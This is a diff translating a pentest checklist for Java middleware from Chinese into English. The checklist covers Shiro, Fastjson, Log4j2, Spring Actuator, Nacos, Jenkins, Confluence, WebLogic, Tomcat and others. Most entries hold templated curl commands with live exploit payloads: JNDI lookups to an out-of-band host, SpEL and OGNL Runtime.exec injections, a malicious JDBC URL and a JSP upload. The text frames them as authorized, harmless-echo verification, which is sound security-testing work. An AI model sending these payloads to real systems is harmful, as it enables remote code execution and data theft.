@@ -1,8 +1,8 @@
 [
   {
-    "title": "Shiro rememberMe 反序列化：识别与边界",
-    "description": "先确认 Shiro 与 rememberMe 处理链，再用 OOB/无害回显验证，不直接上破坏性 gadget。",
-    "detail": "识别：请求带 Cookie rememberMe=deleteMe，响应 Set-Cookie 仍出现 rememberMe=deleteMe 说明 Shiro 处理了该 Cookie。版本线索：响应头/错误页/依赖泄露。验证优先级：DNS/HTTP OOB > 无害命令回显（echo 标记）> 文件写入。误报：其他框架也设同名 Cookie；WAF 直接吞掉。",
+    "title": "Shiro rememberMe deserialization: identification and boundary",
+    "description": "First confirm the Shiro and rememberMe handling chain, then verify with OOB / a harmless echo, and do not go straight to a destructive gadget.",
+    "detail": "Identification: send a request with the Cookie rememberMe=deleteMe, if the response Set-Cookie still contains rememberMe=deleteMe then Shiro processed that cookie. Version leads: response headers / error page / dependency leaks. Verification priority: DNS/HTTP OOB > harmless command echo (an echo marker) > file write. False positives: another framework sets a cookie with the same name; the WAF swallows it.",
     "commands": [
       "curl -sS -D - -o /dev/null 'https://{{TARGET}}/' -H 'Cookie: rememberMe=deleteMe' | grep -i rememberMe",
       "curl -sS 'https://{{TARGET}}/' -H 'Cookie: rememberMe={{PAYLOAD}}' -o /tmp/shiro.out -w '%{http_code}\\n'"
@@ -19,9 +19,9 @@
     "source": "https://owasp.org/www-community/vulnerabilities/Deserialization_of_untrusted_data"
   },
   {
-    "title": "Fastjson autoType：版本与 OOB 探测",
-    "description": "用 @type 探测与 OOB 回连确认 Fastjson 反序列化面，避免直接命令执行。",
-    "detail": "步骤：1) 找 JSON 接口（Content-Type/JSON body）；2) 发 @type 探测（java.net.Inet4Address 等）观察 DNS/HTTP；3) 记录版本/依赖（1.2.24/1.2.47/1.2.68/1.2.80 等差异）；4) 做无害回显。误报：Jackson/Gson 解析器、WAF 拦截。\n验证：以返回差异与 OOB 回连记录对照版本基线，只有回连/反序列化证据落地才算命中。",
+    "title": "Fastjson autoType: version and OOB probing",
+    "description": "Use @type probing and OOB callbacks to confirm the Fastjson deserialization surface, and avoid going straight to command execution.",
+    "detail": "Steps: 1) Find the JSON interfaces (Content-Type / JSON body); 2) Send @type probes (java.net.Inet4Address etc.) and observe DNS/HTTP; 3) Record the version/dependencies (the differences between 1.2.24/1.2.47/1.2.68/1.2.80 etc.); 4) Do a harmless echo. False positives: a Jackson/Gson parser, the WAF intercepts.\nVerification: compare the response differences and the OOB callback records against the version baseline, only a callback / deserialization evidence that lands counts as a hit.",
     "commands": [
       "curl -sS -X POST 'https://{{TARGET}}/api/json' -H 'Content-Type: application/json' --data '{\"@type\":\"java.net.Inet4Address\",\"val\":\"{{OOB_HOST}}\"}' -w '%{http_code}\\n'",
       "curl -sS -X POST 'https://{{TARGET}}/api/json' -H 'Content-Type: application/json' --data '{\"@type\":\"java.lang.AutoCloseable\"}' -w '%{http_code}\\n'"
@@ -37,9 +37,9 @@
     "source": "https://owasp.org/www-community/vulnerabilities/Deserialization_of_untrusted_data"
   },
   {
-    "title": "Log4j2 JNDI：入口枚举与 OOB",
-    "description": "在 header/参数/表单/日志字段注入 JNDI，靠自有 OOB 平台确认，不依赖回显。",
-    "detail": "入口：User-Agent、X-Forwarded-For、Referer、Cookie、搜索参数、登录用户名、上传文件名。payload：${jndi:ldap://...}、${jndi:dns://...}、大小写/嵌套混淆。验证：OOB 平台收到 DNS/LDAP 请求。误报：WAF 清洗、非 Log4j2、日志未落盘。",
+    "title": "Log4j2 JNDI: entry point enumeration and OOB",
+    "description": "Inject JNDI into headers/parameters/forms/log fields and confirm it with your own OOB platform instead of relying on the echo.",
+    "detail": "Entry points: User-Agent, X-Forwarded-For, Referer, Cookie, search parameters, login username, uploaded file name. Payloads: ${jndi:ldap://...}, ${jndi:dns://...}, case / nested obfuscation. Verification: the OOB platform receives the DNS/LDAP request. False positives: the WAF sanitizes it, it is not Log4j2, the log is not written to disk.",
     "commands": [
       "curl -sS 'https://{{TARGET}}/' -H 'User-Agent: ${jndi:ldap://{{OOB_HOST}}/ua}' -o /dev/null -w '%{http_code}\\n'",
       "curl -sS 'https://{{TARGET}}/login' -H 'X-Forwarded-For: ${jndi:dns://{{OOB_HOST}}/xff}' --data 'user=${jndi:ldap://{{OOB_HOST}}/user}&pass=x' -o /dev/null -w '%{http_code}\\n'"
@@ -56,9 +56,9 @@
     "source": "https://owasp.org/www-community/vulnerabilities/Log4Shell"
   },
   {
-    "title": "Spring Boot Actuator：env/heapdump 取证",
-    "description": "确认 Actuator 暴露面，优先 env/heapdump 提取配置线索，作为高价值证据。",
-    "detail": "路径：/actuator、/actuator/env、/actuator/configprops、/actuator/heapdump、/actuator/mappings、/actuator/beans。验证：200 且返回 JSON/二进制；heapdump 文件头为 JAVA PROFILE。误报：统一登录跳转、反代默认页。",
+    "title": "Spring Boot Actuator: env / heapdump forensics",
+    "description": "Confirm the Actuator exposure surface, prefer env/heapdump to extract configuration leads, as high-value evidence.",
+    "detail": "Paths: /actuator, /actuator/env, /actuator/configprops, /actuator/heapdump, /actuator/mappings, /actuator/beans. Verification: 200 and it returns JSON/binary; the heapdump file header is JAVA PROFILE. False positives: a uniform login redirect, the reverse proxy default page.",
     "commands": [
       "for p in actuator actuator/env actuator/configprops actuator/heapdump actuator/mappings; do code=$(curl -sS -o /tmp/a_$RANDOM -w '%{http_code}' \"https://{{TARGET}}/$p\"); echo \"$code $p\"; done",
       "curl -sS -o heapdump.bin -w '%{http_code} %{size_download}\\n' 'https://{{TARGET}}/actuator/heapdump'; file heapdump.bin"
@@ -75,9 +75,9 @@
     "source": "https://docs.spring.io/spring-boot/reference/actuator/endpoints.html"
   },
   {
-    "title": "Spring Cloud Gateway Actuator 注入（CVE-2022-22947）",
-    "description": "在授权环境确认 Gateway Actuator 可写路由导致 SpEL 执行，优先无害回显。",
-    "detail": "前置：/actuator/gateway 可访问且可 POST 路由。步骤：1) 确认 actuator 暴露；2) 添加含 SpEL 的 filter 路由；3) 触发 refresh；4) 用 echo 标记验证；5) 清理路由。验证：命令输出标记。误报：只读 actuator、WAF。",
+    "title": "Spring Cloud Gateway Actuator injection (CVE-2022-22947)",
+    "description": "In an authorized environment, confirm that a writable Gateway Actuator route leads to SpEL execution, preferring a harmless echo.",
+    "detail": "Prerequisite: /actuator/gateway is accessible and routes can be POSTed. Steps: 1) Confirm the actuator is exposed; 2) Add a filter route containing SpEL; 3) Trigger a refresh; 4) Verify with an echo marker; 5) Clean up the route. Verification: the command output contains the marker. False positives: a read-only actuator, the WAF.",
     "commands": [
       "curl -sS 'https://{{TARGET}}/actuator/gateway/routes' -w '\\n%{http_code}\\n'",
       "curl -sS -X POST 'https://{{TARGET}}/actuator/gateway/routes/{{ROUTE}}' -H 'Content-Type: application/json' --data '{\"uri\":\"http://example.com\",\"filters\":[{\"name\":\"AddResponseHeader\",\"args\":{\"name\":\"X-Test\",\"value\":\"#{T(java.lang.Runtime).getRuntime().exec(\\\"echo TEST\\\")}\"}}]}' -w '%{http_code}\\n'"
@@ -94,9 +94,9 @@
     "source": "https://spring.io/security/cve-2022-22947"
   },
   {
-    "title": "Nacos 未授权/默认 token 密钥",
-    "description": "检查 Nacos 控制台与 API 是否匿名可读，以及默认 token.secret.key 是否可伪造登录。",
-    "detail": "路径：/nacos/、/nacos/v1/auth/users、/nacos/v1/cs/configs、/nacos/v1/ns/instance/list。验证：匿名返回用户/配置/实例；或用默认 secret key 伪造 JWT 后访问用户列表。误报：登录页、网关拦截。",
+    "title": "Nacos unauthorized access / default token secret key",
+    "description": "Check whether the Nacos console and API are anonymously readable, and whether the default token.secret.key allows a forged login.",
+    "detail": "Paths: /nacos/, /nacos/v1/auth/users, /nacos/v1/cs/configs, /nacos/v1/ns/instance/list. Verification: users/configs/instances are returned anonymously, or a JWT is forged with the default secret key and the user list is reachable. False positives: a login page, the gateway intercepts.",
     "commands": [
       "curl -sS 'https://{{TARGET}}/nacos/v1/auth/users?pageNo=1&pageSize=10' -w '\\n%{http_code}\\n'",
       "curl -sS 'https://{{TARGET}}/nacos/v1/cs/configs?dataId=&group=&pageNo=1&pageSize=10' -w '\\n%{http_code}\\n'",
@@ -113,9 +113,9 @@
     "source": "https://nacos.io/"
   },
   {
-    "title": "XXL-JOB executor 未授权",
-    "description": "检查执行器 /run、/log 等接口是否匿名可调用，确认是否能触发任务或读取日志。",
-    "detail": "路径：/run、/log、/logDetail、/beat。验证：/run 返回 200 且任务被触发（用测试任务/无害命令）；/log 返回真实日志。误报：accessToken 校验、网关拦截。",
+    "title": "XXL-JOB executor unauthorized access",
+    "description": "Check whether the executor's /run, /log and similar interfaces can be called anonymously, and confirm whether tasks can be triggered or logs read.",
+    "detail": "Paths: /run, /log, /logDetail, /beat. Verification: /run returns 200 and the task is triggered (use a test task / harmless command); /log returns real logs. False positives: accessToken validation, the gateway intercepts.",
     "commands": [
       "curl -sS -X POST 'https://{{TARGET}}:9999/run' -H 'Content-Type: application/json' --data '{\"jobId\":1,\"executorHandler\":\"demoJobHandler\",\"executorParams\":\"\",\"executorBlockStrategy\":\"SERIAL_EXECUTION\",\"executorTimeout\":0,\"logId\":1,\"logDateTime\":0,\"glueType\":\"BEAN\",\"glueSource\":\"\",\"glueUpdatetime\":0,\"broadcastIndex\":0,\"broadcastTotal\":1}' -w '%{http_code}\\n'",
       "curl -sS 'https://{{TARGET}}:9999/log?jobId=1&fromLineNum=1' -w '\\n%{http_code}\\n'"
@@ -131,9 +131,9 @@
     "source": "https://www.xuxueli.com/xxl-job/"
   },
   {
-    "title": "Jenkins 脚本控制台与 CLI",
-    "description": "确认匿名/弱口令可进 Jenkins 后，优先用脚本控制台做无害回显，不落地持久化。",
-    "detail": "入口：/script、/cli、/manage、/asynchPeople/。验证：登录后脚本控制台可执行 Groovy（echo 标记）；CLI 可列 job。误报：登录墙、CSRF。",
+    "title": "Jenkins script console and CLI",
+    "description": "After confirming that Jenkins is reachable anonymously or with weak credentials, prefer a harmless echo in the script console and do not land persistence.",
+    "detail": "Entry points: /script, /cli, /manage, /asynchPeople/. Verification: after logging in the script console can execute Groovy (an echo marker); the CLI can list jobs. False positives: a login wall, CSRF.",
     "commands": [
       "curl -sS -u '{{USER}}:{{PASS}}' 'https://{{TARGET}}/api/json?tree=jobs[name]' -w '\\n%{http_code}\\n'",
       "curl -sS -u '{{USER}}:{{PASS}}' -X POST 'https://{{TARGET}}/scriptText' --data-urlencode 'script=println(\"TEST_OK\")' -w '\\n%{http_code}\\n'"
@@ -149,9 +149,9 @@
     "source": "https://www.jenkins.io/doc/book/security/"
   },
   {
-    "title": "GitLab 版本与未授权面",
-    "description": "识别 GitLab 版本，检查公开项目/注册/GraphQL/导入等未授权面，再匹配 CVE。",
-    "detail": "指纹：/help、/users/sign_in 页面版本、/api/v4/version（需 token）。未授权面：公开项目、公开 snippet、注册开关、导入 URL、GraphQL introspection。验证：匿名可读私有数据或触发已知 CVE 行为。误报：版本号可见但已打补丁。",
+    "title": "GitLab version and unauthorized surfaces",
+    "description": "Identify the GitLab version, check the unauthorized surfaces such as public projects/registration/GraphQL/import, and only then match CVEs.",
+    "detail": "Fingerprint: /help, the version on the /users/sign_in page, /api/v4/version (a token is required). Unauthorized surfaces: public projects, public snippets, the registration switch, import URLs, GraphQL introspection. Verification: private data is readable anonymously, or the behaviour of a known CVE is triggered. False positives: the version number is visible but the issue is already patched.",
     "commands": [
       "curl -sS 'https://{{TARGET}}/help' | grep -oiE 'GitLab (Community|Enterprise) Edition [0-9.]+' | head -1",
       "curl -sS 'https://{{TARGET}}/api/v4/projects?visibility=public&per_page=5' -w '\\n%{http_code}\\n'",
@@ -169,9 +169,9 @@
     "source": "https://docs.gitlab.com/ee/security/"
   },
   {
-    "title": "Confluence OGNL 注入识别（CVE-2022-26134）",
-    "description": "用无害 OGNL 表达式/响应差异确认 Confluence 版本与注入面，不执行命令。",
-    "detail": "指纹：/login.action、/pages/viewpage.action、页面版本。验证：在 URL 路径注入 OGNL 表达式，观察响应变化；或用公开检测模板。误报：WAF、已修复版本。",
+    "title": "Confluence OGNL injection identification (CVE-2022-26134)",
+    "description": "Use a harmless OGNL expression / response difference to confirm the Confluence version and injection surface, without executing commands.",
+    "detail": "Fingerprint: /login.action, /pages/viewpage.action, the page version. Verification: inject an OGNL expression into the URL path and observe the response change; or use a public detection template. False positives: the WAF, an already fixed version.",
     "commands": [
       "curl -sS -o /dev/null -w '%{http_code}\\n' 'https://{{TARGET}}/login.action'",
       "curl -sS -o /tmp/conf.out -w '%{http_code}\\n' 'https://{{TARGET}}/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.getInputStream%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22echo%20TEST%22%29%29%29%29%7D/'"
@@ -188,9 +188,9 @@
     "source": "https://confluence.atlassian.com/security/"
   },
   {
-    "title": "WebLogic 控制台与 T3 协议面",
-    "description": "识别 WebLogic 控制台/版本，检查 T3/IIOP 是否暴露，再匹配历史反序列化 CVE。",
-    "detail": "指纹：/console/login/LoginForm.jsp、/wls-wsat、错误页版本。T3：7001 端口 T3 握手。验证：版本匹配后用公开检测/无害回显；优先 OOB。误报：端口开放但协议不匹配、已打补丁。",
+    "title": "WebLogic console and the T3 protocol surface",
+    "description": "Identify the WebLogic console/version, check whether T3/IIOP is exposed, and only then match historical deserialization CVEs.",
+    "detail": "Fingerprint: /console/login/LoginForm.jsp, /wls-wsat, the error page version. T3: a T3 handshake on port 7001. Verification: after the version match use a public detection / a harmless echo; prefer OOB. False positives: the port is open but the protocol does not match, it is already patched.",
     "commands": [
       "curl -sS -o /dev/null -w '%{http_code}\\n' 'https://{{TARGET}}:7002/console/login/LoginForm.jsp'",
       "printf 't3 12.2.1\\nas:255\\n\\n' | timeout 5 nc -v {{TARGET}} 7001"
@@ -207,9 +207,9 @@
     "source": "https://www.oracle.com/security-alerts/"
   },
   {
-    "title": "Tomcat Manager 弱口令与 AJP 暴露",
-    "description": "检查 Tomcat Manager 是否可登录、AJP 8009 是否暴露，再评估部署/文件读取风险。",
-    "detail": "路径：/manager/html、/host-manager/html。AJP：8009 端口 Ghostcat 类漏洞。验证：Manager 登录后可见应用；AJP 可读取 WEB-INF/web.xml（无害文件）。误报：401、网络隔离。",
+    "title": "Tomcat Manager weak credentials and AJP exposure",
+    "description": "Check whether Tomcat Manager can be logged into and whether AJP 8009 is exposed, then assess the deployment / file read risk.",
+    "detail": "Paths: /manager/html, /host-manager/html. AJP: Ghostcat-type vulnerabilities on port 8009. Verification: the applications are visible after logging into the Manager; AJP can read WEB-INF/web.xml (a harmless file). False positives: 401, network isolation.",
     "commands": [
       "curl -sS -u '{{USER}}:{{PASS}}' 'https://{{TARGET}}/manager/html' -o /tmp/tm.html -w '%{http_code}\\n'",
       "curl -sS -o /dev/null -w '%{http_code}\\n' 'http://{{TARGET}}:8009/'"
@@ -226,9 +226,9 @@
     "source": "https://tomcat.apache.org/tomcat-9.0-doc/manager-howto.html"
   },
   {
-    "title": "JDBC 反序列化/连接串注入识别",
-    "description": "在可控 JDBC URL/数据源配置场景，确认是否可触发反序列化或任意文件读取。",
-    "detail": "入口：数据源配置、导入连接、报表/同步任务。测试：MySQL autoDeserialize、PostgreSQL socketFactory、H2 INIT、 Derby 等；优先 OOB/无害文件读取。验证：OOB 命中或读取已知无害文件。误报：白名单驱动、配置不可控。",
+    "title": "JDBC deserialization / connection string injection identification",
+    "description": "In a scenario with a controllable JDBC URL / datasource configuration, confirm whether deserialization or arbitrary file read can be triggered.",
+    "detail": "Entry points: datasource configuration, import connections, report/sync jobs. Tests: MySQL autoDeserialize, PostgreSQL socketFactory, H2 INIT, Derby etc.; prefer OOB / harmless file read. Verification: an OOB hit or the read of a known harmless file. False positives: allowlisted drivers, the configuration is not controllable.",
     "commands": [
       "curl -sS -X POST 'https://{{TARGET}}/api/datasource/test' -H 'Content-Type: application/json' --data '{\"url\":\"jdbc:mysql://{{OOB_HOST}}:3306/test?autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor\",\"user\":\"x\",\"password\":\"x\"}' -w '%{http_code}\\n'"
     ],
@@ -243,9 +243,9 @@
     "source": "https://owasp.org/www-community/vulnerabilities/Deserialization_of_untrusted_data"
   },
   {
-    "title": "Java RMI/JNDI 服务暴露",
-    "description": "识别 RMI Registry/LDAP 服务，评估是否可绑定/查找远程对象，作为内网横向入口。",
-    "detail": "端口：1099 RMI、389/636 LDAP、1389。步骤：1) 端口/协议识别；2) RMI Registry list；3) LDAP 匿名 bind/搜索；4) 验证对象绑定。误报：端口开放但需认证。",
+    "title": "Java RMI / JNDI service exposure",
+    "description": "Identify RMI Registry / LDAP services, assess whether remote objects can be bound or looked up, as an intranet lateral-movement entry point.",
+    "detail": "Ports: 1099 RMI, 389/636 LDAP, 1389. Steps: 1) Port/protocol identification; 2) RMI Registry list; 3) LDAP anonymous bind/search; 4) Verify the object binding. False positives: the port is open but authentication is required.",
     "commands": [
       "timeout 5 nc -v {{TARGET}} 1099",
       "ldapsearch -x -H ldap://{{TARGET}}:389 -s base -b '' namingContexts 2>&1 | head -20"
@@ -262,9 +262,9 @@
     "source": "https://owasp.org/www-community/attacks/Server_Side_Request_Forgery"
   },
   {
-    "title": "Java 上传到 JSP 解析的验证边界",
-    "description": "在授权测试环境验证上传目录是否解析 JSP/JSPX，使用无害标记文件，不落地 webshell。",
-    "detail": "步骤：1) 确认上传目录与访问路径；2) 上传仅输出固定标记的 JSP（如 TEST_OK）；3) 访问确认解析；4) 立即删除（如接口支持）。验证：页面输出 TEST_OK。误报：上传成功但静态返回、目录不可访问。",
+    "title": "Java upload-to-JSP parsing verification boundary",
+    "description": "In an authorized test environment verify whether the upload directory parses JSP/JSPX, using a harmless marker file and not landing a webshell.",
+    "detail": "Steps: 1) Confirm the upload directory and the access path; 2) Upload a JSP that only outputs a fixed marker (e.g. TEST_OK); 3) Access it to confirm parsing; 4) Delete it immediately (if the interface supports it). Verification: the page outputs TEST_OK. False positives: the upload succeeds but is served statically, the directory is not accessible.",
     "commands": [
       "printf '<%% out.println(\"TEST_OK\"); %%>' > test.jsp",
       "curl -sS -F 'file=@test.jsp;filename=test.jsp' 'https://{{TARGET}}/upload' -H 'Cookie: {{COOKIE}}' -w '%{http_code}\\n'",
